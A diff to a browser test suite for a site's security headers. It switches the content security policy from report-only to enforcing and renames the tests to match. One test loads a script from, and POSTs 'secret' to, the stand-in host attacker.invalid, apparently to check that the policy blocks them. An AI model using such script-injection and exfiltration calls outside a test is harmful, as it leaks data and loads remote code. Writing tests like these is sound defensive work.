@@ -9,13 +9,13 @@ test.describe("security headers", () => {
       expect(headers["x-frame-options"], path).toBe("DENY");
       expect(headers["referrer-policy"], path).toBe("strict-origin-when-cross-origin");
       expect(headers["permissions-policy"], path).toContain("camera=()");
-      expect(headers["content-security-policy-report-only"], path).toContain("frame-ancestors 'none'");
+      expect(headers["content-security-policy"], path).toContain("frame-ancestors 'none'");
     }
   });
 
-  // The policy only reports for now: this is what proves it can start refusing without breaking the globe.
+  // The policy refuses for real: a page that reports a violation is a page with something broken.
   for (const path of ["/", "/login"]) {
-    test(`the content security policy reports nothing on ${path}`, async ({ page }) => {
+    test(`the content security policy refuses nothing on ${path}`, async ({ page }) => {
       const violations: string[] = [];
       page.on("console", (message) => {
         if (message.text().includes("Content Security Policy")) violations.push(message.text());
@@ -39,9 +39,7 @@ test.describe("security headers", () => {
       const foreign = document.createElement("script");
       foreign.src = "https://attacker.invalid/payload.js";
       document.head.append(foreign);
-      await fetch("https://attacker.invalid/steal", { method: "POST", body: "secret", mode: "no-cors" }).catch(
-        () => {},
-      );
+      await fetch("https://attacker.invalid/steal", { method: "POST", body: "secret" }).catch(() => {});
 
       const inline = document.createElement("script");
       inline.textContent = "window.inlineScriptRan = true";
